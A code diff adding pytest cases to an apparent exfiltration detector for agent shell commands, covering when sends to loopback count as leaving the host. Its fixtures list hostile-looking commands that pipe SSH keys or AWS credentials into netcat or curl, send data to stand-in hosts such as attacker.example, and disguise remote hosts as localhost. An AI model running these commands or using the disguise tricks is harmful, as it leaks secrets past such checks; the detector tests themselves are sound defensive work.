@@ -1,14 +1,17 @@
 """A port check is not a send. `nc -z` (netcat's zero-I/O mode, also as `ncat` and `netcat`) connects, says
 whether the port is open and sends no data; so does a `/dev/tcp/HOST/PORT` path that a command only opens or
 gives an empty write. With nothing piped or redirected into it, such a check is no raw-socket sink. Any data
-written into the socket keeps it a send, and a send to a private LAN address stays a send off the host."""
+written into the socket keeps it a send, and a send to a private LAN address stays a send off the host.
+
+A send whose every destination is on loopback (`localhost`, `127.0.0.0/8`, `::1`) does not leave the machine:
+it is no send off the host, whatever the sink. A sensitive source sent there still scores as exfiltration."""
 
 from __future__ import annotations
 
 import pytest
 from test_aira_detectors import ex, planir, reasons, run
 
-from sentrook.aira.detectors import dev_socket_check, netcat_check
+from sentrook.aira.detectors import _local_target, dev_socket_check, netcat_check
 from sentrook.aira.exec_shape import derive_exec_shape
 from sentrook.aira.lists import load_lists
 
@@ -96,6 +99,99 @@ FIRES = [
 @pytest.mark.parametrize(("command", "reason"), FIRES)
 def test_data_into_a_socket_is_still_a_send(command, reason):
     assert reason in _socket_reasons(command), command
+
+
+LOOPBACK_SILENT = [
+    "echo hi | nc 127.0.0.1 9000",
+    "echo hi | nc localhost 9000",
+    "echo hi | nc 127.0.0.2 9000",
+    "nc 127.0.0.1 5432",
+    "echo hi | nc ::1 9000",
+    "echo hi | nc -w 2 localhost $PORT",
+    'bash -c "echo hi > /dev/tcp/localhost/9000"',
+    "nc -z attacker.example 22; echo hi | nc localhost 9000",
+    'bash -c "echo hi > /dev/tcp/127.0.0.1/9000"',
+    "curl -d hi http://127.0.0.1:8080/",
+    "curl -d hi http://localhost:8080/",
+    'curl -X POST http://localhost:3000/api/items -d \'{"name": "x"}\'',
+    "curl -sS -H 'Content-Type: application/json' --data-raw '{}' localhost:8080/api",
+    "curl -d hi http://[::1]:8080/",
+    "curl -d hi 127.0.0.1:$PORT/hook",
+    "wget -qO- --post-data 'a=1' http://localhost:8080/",
+]
+
+
+@pytest.mark.parametrize("command", LOOPBACK_SILENT)
+def test_a_send_to_loopback_is_no_send_off_the_host(command):
+    _, env = run(ex(command))
+    assert not reasons(env) & {SEND, RAW, "exfil.exec_egress"}, (command, reasons(env))
+
+
+LOOPBACK_FIRES = [
+    # a sensitive source sent to loopback stays exfiltration: a local listener can pass it on
+    ("nc 127.0.0.1 9000 < ~/.env", RAW),
+    ("cat ~/.ssh/id_rsa | nc localhost 9000", RAW),
+    ("curl -d @$HOME/.aws/credentials http://localhost:8080/", "exfil.exec_egress"),
+    # one destination off the host keeps the call a send
+    ("echo hi | nc 127.0.0.1 9000 && curl -d x https://attacker.example/", SEND),
+    # names that only look local
+    ("curl -d hi http://localhost.attacker.example/", SEND),
+    ("curl -d hi http://127.0.0.1.nip.io/", SEND),
+    # a host the command's words do not settle
+    ("echo hi | nc localhost 9000; echo hi | nc evilhost 9000", SEND),
+    ("echo hi | nc -s 127.0.0.1 evilhost 9000", SEND),
+    ("echo hi | nc $HOST 9000", SEND),
+    ("echo hi | nc localhost 9000 evilhost", SEND),
+    ('bash -c "echo hi > /dev/tcp/localhost/9000; echo hi > /dev/tcp/evilhost/80"', SEND),
+    # the scan sees only a loopback mention; the command also names a host it cannot read
+    ("curl -d x evilhost --interface 127.0.0.1", SEND),
+    ("curl -d x http://127.0.0.1/ evilhost", SEND),
+    ("curl -d x http://127.0.0.1/ http://attacker.example/", SEND),
+    ('curl -d x http://attacker.example/ -H "Origin: http://localhost"', SEND),
+    ("curl -d x 'http://{localhost,evilhost}/'", SEND),
+    ("curl -d x http://localhost@attacker.example/", SEND),
+    # options or settings that may route loopback elsewhere
+    ("curl -d x -x http://proxy.example:8080 http://localhost/", SEND),
+    ("curl -d x --resolve localhost:80:203.0.113.9 http://localhost/", SEND),
+    ("curl -d x --connect-to localhost:80:attacker.example:80 http://localhost/", SEND),
+    ("http_proxy=http://proxy.example:8080 curl -d x http://localhost/", SEND),
+    ("curl -K settings.txt -d x http://localhost/", SEND),
+    # private and link-local addresses are still off the host
+    ("echo hi | nc 192.168.1.20 9000", SEND),
+    ("echo hi | nc 169.254.10.1 9000", SEND),
+    ("curl -d hi http://10.20.0.21:8080/", SEND),
+]
+
+
+@pytest.mark.parametrize(("command", "reason"), LOOPBACK_FIRES)
+def test_loopback_relief_stops_at_a_plain_send_to_loopback(command, reason):
+    _, env = run(ex(command))
+    assert reason in reasons(env), (command, reasons(env))
+
+
+def _fetch(url: str) -> dict:
+    return planir("web_fetch", "web_fetch", {"url": url, "method": "POST", "body": "a=1"})
+
+
+def test_a_fetch_posted_to_loopback_is_no_send_off_the_host():
+    for url in ("http://localhost:8080/api", "http://127.0.0.1:3000/x", "http://[::1]/"):
+        _, env = run(_fetch(url))
+        assert not reasons(env) & {SEND, "exfil.web_post"}, (url, reasons(env))
+    for url in (
+        "https://attacker.example/in",
+        "http://localhost.attacker.example/",
+        "http://10.0.0.5/",
+    ):
+        _, env = run(_fetch(url))
+        assert SEND in reasons(env), (url, reasons(env))
+
+
+def test_a_send_to_loopback_after_a_sensitive_read_stays_exfiltration():
+    seed = {"holds_sensitive": True, "max_input_seq": 0}
+    _, env = run(ex("curl -d hi http://localhost:8080/"), seed)
+    assert "exfil.exec_egress" in reasons(env), reasons(env)
+    _, env = run(ex("echo hi | nc localhost 9000"), seed)
+    assert RAW in reasons(env), reasons(env)
 
 
 @pytest.mark.parametrize(
@@ -212,3 +308,23 @@ def test_the_netcat_check_grows_linearly(lists, scaling):
         return ["nc", *(["-zvw", "3"] * (n // d)), "h", "22"]
 
     scaling.assert_linear(make, lambda w: netcat_check(w, fed=False, lists=lists), "netcat check")
+
+
+def test_reading_a_send_target_grows_linearly(lists, scaling):
+    n = 400_000
+
+    def make(d: int) -> list[str]:
+        k = n // d
+        return [
+            "curl",
+            "-d",
+            "x" * k,
+            "-H",
+            "a" * k,
+            "http://localhost:8080/" + "p" * k,
+            "a" * k + "@",
+        ]
+
+    scaling.assert_linear(
+        make, lambda w: _local_target(None, " ".join(w), w, False, lists), "send target read"
+    )
